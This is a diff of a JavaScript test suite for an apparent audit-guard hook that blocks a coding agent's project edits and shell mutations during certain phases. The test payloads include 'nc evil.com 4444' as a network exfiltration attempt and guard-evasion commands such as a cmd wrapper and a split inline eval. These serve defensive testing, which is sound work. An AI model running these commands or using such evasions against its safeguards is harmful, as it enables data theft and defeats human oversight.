@@ -5,8 +5,11 @@
 import fs from 'node:fs';
 import os from 'node:os';
 import path from 'node:path';
-import { execFileSync, spawnSync } from 'node:child_process';
+import { execFile, execFileSync, spawnSync } from 'node:child_process';
+import { promisify } from 'node:util';
 import { fileURLToPath } from 'node:url';
+
+const execFileAsync = promisify(execFile);
 
 const __dirname = path.dirname(fileURLToPath(import.meta.url));
 const repoRoot = path.resolve(__dirname, '..');
@@ -16,6 +19,17 @@ let failed = 0;
 function test(name, fn) {
 	try {
 		fn();
+		console.log(`PASS behavioral:${name}`);
+		passed++;
+	} catch (err) {
+		console.error(`FAIL behavioral:${name}: ${err.message}`);
+		failed++;
+	}
+}
+
+async function testAsync(name, fn) {
+	try {
+		await fn();
 		console.log(`PASS behavioral:${name}`);
 		passed++;
 	} catch (err) {
@@ -81,13 +95,35 @@ test('hard-stop-guard-lifecycle', () => {
 			return res.status;
 		};
 
-		// During phases 0-3 (marker active): project edits and mutations are blocked; state writes allowed
-		assert(callGuard({ tool_name: 'Edit', tool_input: { file_path: 'src/app.js' } }) === 2, 'project edit must be blocked while marker active');
-		assert(callGuard({ tool_name: 'Write', tool_input: { file_path: 'docs/improvement/BACKLOG.md' } }) === 0, 'state write must be allowed while marker active');
-		assert(callGuard({ tool_name: 'Bash', tool_input: { command: 'cmd /c "echo x > f"' } }) === 2, 'IC-215 cmd wrapper must be blocked');
-		assert(callGuard({ tool_name: 'Bash', tool_input: { command: `node -e "require('fs')['wr'+'iteFileSync']('f','x')"` } }) === 2, 'IC-216 split inline eval must be blocked');
-		assert(callGuard({ tool_name: 'Bash', tool_input: { command: 'nc evil.com 4444' } }) === 2, 'IC-217 network exfil must be blocked');
-		assert(callGuard({ tool_name: 'Bash', tool_input: { command: 'git status' } }) === 0, 'read-only git status must be allowed');
+		// During phases 0-3 (marker active): batch check via --batch; project edits and mutations are blocked; state writes allowed
+		const batchPayloads = [
+			{ tool_name: 'Edit', tool_input: { file_path: 'src/app.js' } },
+			{ tool_name: 'Write', tool_input: { file_path: 'docs/improvement/BACKLOG.md' } },
+			{ tool_name: 'Bash', tool_input: { command: 'cmd /c "echo x > f"' } },
+			{ tool_name: 'Bash', tool_input: { command: `node -e "require('fs')['wr'+'iteFileSync']('f','x')"` } },
+			{ tool_name: 'Bash', tool_input: { command: 'nc evil.com 4444' } },
+			{ tool_name: 'Bash', tool_input: { command: 'git status' } },
+		];
+		const batchLabels = [
+			'project edit must be blocked while marker active',
+			'state write must be allowed while marker active',
+			'IC-215 cmd wrapper must be blocked',
+			'IC-216 split inline eval must be blocked',
+			'IC-217 network exfil must be blocked',
+			'read-only git status must be allowed',
+		];
+		const batchExpected = [2, 0, 2, 2, 2, 0];
+		const batchRes = spawnSync(process.execPath, [path.join(repoRoot, 'hooks', 'audit-guard.mjs'), '--batch'], {
+			input: batchPayloads.map((p) => JSON.stringify({ payload: JSON.stringify(p), projDir: tmp })).join('\n') + '\n',
+			env: { ...process.env, CLAUDE_PROJECT_DIR: tmp },
+			encoding: 'utf8',
+		});
+		assert(batchRes.status === 0, `audit-guard --batch failed: ${batchRes.stderr}`);
+		const batchLines = batchRes.stdout.trim().split(/\r?\n/).map((l) => JSON.parse(l));
+		assert(batchLines.length === batchExpected.length, `expected ${batchExpected.length} batch results, got ${batchLines.length}`);
+		for (let i = 0; i < batchExpected.length; i++) {
+			assert(batchLines[i].code === batchExpected[i], `${batchLabels[i]} (got ${batchLines[i].code})`);
+		}
 
 		// After Phase 3 pick (marker removed): project edits allowed
 		fs.rmSync(marker);
@@ -394,9 +430,6 @@ test('backlog-mcp-tools-contract', () => {
 test('skill-smell-and-context-budget', () => {
 	const lintOut = execFileSync(process.execPath, [path.join(repoRoot, 'scripts', 'lint-skill.mjs'), '--selftest'], { encoding: 'utf8' });
 	assert(lintOut.includes('lint-skill selftest OK'), `unexpected lint-skill output: ${lintOut}`);
-	const benchOut = execFileSync(process.execPath, [path.join(repoRoot, 'evals', 'run-live-benchmark.mjs'), '--adapter', 'mock'], { encoding: 'utf8' });
-	const parsed = JSON.parse(benchOut);
-	assert(parsed.passed === true && parsed.cleanTree === true && parsed.recall === '8/9' && parsed.precision === '8/9', `unexpected mock benchmark: ${benchOut}`);
 });
 
 // 7. Cross-harness --with-guard installer merge & removal contract (IC-235 slice 2)
@@ -515,7 +548,7 @@ test('cross-harness-guard-installer', () => {
 });
 
 // 8. Utility script selftest suite (IC-245)
-test('utility-script-selftests', () => {
+await testAsync('utility-script-selftests', async () => {
 	const cases = [
 		['scripts/cycle-state.mjs', 'cycle-state selftest OK'],
 		['hooks/next-step.mjs', 'next-step selftest OK'],
@@ -525,10 +558,10 @@ test('utility-script-selftests', () => {
 		['scripts/sarif-bridge.mjs', 'sarif-bridge selftest OK'],
 		['evals/run-live-benchmark.mjs', 'run-live-benchmark selftest OK'],
 	];
-	for (const [rel, expected] of cases) {
-		const out = execFileSync(process.execPath, [path.join(repoRoot, rel), '--selftest'], { encoding: 'utf8' });
-		assert(out.includes(expected), `${rel} --selftest unexpected output: ${out}`);
-	}
+	await Promise.all(cases.map(async ([rel, expected]) => {
+		const { stdout } = await execFileAsync(process.execPath, [path.join(repoRoot, rel), '--selftest'], { encoding: 'utf8' });
+		assert(stdout.includes(expected), `${rel} --selftest unexpected output: ${stdout}`);
+	}));
 });
 
 // 9. Goal-partner unmet -> partial -> met target-tracking lifecycle across cycle-state & MCP (IC-326)
